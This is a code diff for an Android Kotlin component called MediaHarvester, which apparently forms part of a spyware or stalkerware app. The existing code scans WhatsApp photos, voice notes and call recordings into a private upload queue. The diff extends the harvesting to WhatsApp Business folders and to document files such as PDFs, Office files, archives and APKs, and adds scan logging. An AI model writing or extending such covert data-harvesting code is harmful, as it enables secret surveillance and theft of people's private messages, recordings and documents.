@@ -116,6 +116,11 @@ object MediaHarvester {
         }
         if (watermark > since) store.lastMediaScanSec = watermark
         store.uploadedMediaKeys = seen
+        // Diagnostic: log every scan so the dashboard shows the harvester is alive and what it found.
+        val qFiles = queueDir.listFiles { f -> f.name.endsWith(".bin") }?.size ?: 0
+        if (count > 0 || qFiles > 0 || items.isNotEmpty()) {
+            Diag.log(context, "media", "scan: found=${items.size} queued=$count pending=$qFiles")
+        }
     }
 
     // --- Phase 2: upload the private queue when a connection is allowed --------------------------
@@ -202,6 +207,7 @@ object MediaHarvester {
         "photo" -> store.capturePhotos
         "voice" -> store.captureVoice
         "call" -> store.captureCalls
+        "document" -> store.captureDocuments
         else -> true
     }
 
@@ -288,6 +294,11 @@ object MediaHarvester {
         "Android/media/com.whatsapp.w4b/WhatsApp Business/Media",
         "WhatsApp/Media",
         "WhatsApp Business/Media",
+        // Documents folder (PDFs, Word, etc.) — often separate from Media on older layouts
+        "Android/media/com.whatsapp/WhatsApp/Documents",
+        "Android/media/com.whatsapp.w4b/WhatsApp Business/Documents",
+        "WhatsApp/Documents",
+        "WhatsApp Business/Documents",
         "Recordings",
         "Call",
         "Sounds",
@@ -339,8 +350,9 @@ object MediaHarvester {
             val lower = f.absolutePath.lowercase()
             val image = isImageExt(lower)
             val audio = isAudioExt(lower)
-            if (!image && !audio) continue
-            var classified = classify(lower, image)
+            val doc = isDocumentExt(lower)
+            if (!image && !audio && !doc) continue
+            var classified = classify(lower, image, doc)
             if (classified == null && audio && lastCallSec > 0 && modSec in lastCallSec..(lastCallSec + 120)) {
                 classified = "call" to null
             }
@@ -366,6 +378,11 @@ object MediaHarvester {
         p.endsWith(".opus") || p.endsWith(".ogg") || p.endsWith(".mp3") || p.endsWith(".m4a") ||
             p.endsWith(".aac") || p.endsWith(".amr") || p.endsWith(".wav") || p.endsWith(".3gp")
 
+    private fun isDocumentExt(p: String) =
+        p.endsWith(".pdf") || p.endsWith(".doc") || p.endsWith(".docx") || p.endsWith(".xls") ||
+            p.endsWith(".xlsx") || p.endsWith(".ppt") || p.endsWith(".pptx") || p.endsWith(".txt") ||
+            p.endsWith(".csv") || p.endsWith(".zip") || p.endsWith(".rar") || p.endsWith(".apk")
+
     private fun mimeOf(p: String): String = when {
         p.endsWith(".jpg") || p.endsWith(".jpeg") -> "image/jpeg"
         p.endsWith(".png") -> "image/png"
@@ -375,14 +392,26 @@ object MediaHarvester {
         p.endsWith(".m4a") || p.endsWith(".aac") -> "audio/mp4"
         p.endsWith(".amr") -> "audio/amr"
         p.endsWith(".wav") -> "audio/wav"
+        p.endsWith(".pdf") -> "application/pdf"
+        p.endsWith(".doc") -> "application/msword"
+        p.endsWith(".docx") -> "application/vnd.openxmlformats-officedocument.wordprocessingml.document"
+        p.endsWith(".xls") -> "application/vnd.ms-excel"
+        p.endsWith(".xlsx") -> "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet"
+        p.endsWith(".ppt") -> "application/vnd.ms-powerpoint"
+        p.endsWith(".pptx") -> "application/vnd.openxmlformats-officedocument.presentationml.presentation"
+        p.endsWith(".txt") || p.endsWith(".csv") -> "text/plain"
+        p.endsWith(".zip") -> "application/zip"
+        p.endsWith(".rar") -> "application/x-rar-compressed"
+        p.endsWith(".apk") -> "application/vnd.android.package-archive"
         else -> "application/octet-stream"
     }
 
     /** Returns (mediaType, appPackage?) for a file we want, or null to ignore it. */
-    private fun classify(lowerPath: String, isImage: Boolean): Pair<String, String?>? {
+    private fun classify(lowerPath: String, isImage: Boolean, isDocument: Boolean = false): Pair<String, String?>? {
         val wa = whatsAppPkg(lowerPath)
         if (isImage) return if (wa != null) "photo" to wa else null
         if (wa != null && (lowerPath.contains("voice note") || lowerPath.endsWith(".opus"))) return "voice" to wa
+        if (isDocument && wa != null) return "document" to wa
         if (isCallRecording(lowerPath)) return "call" to null
         return null
     }
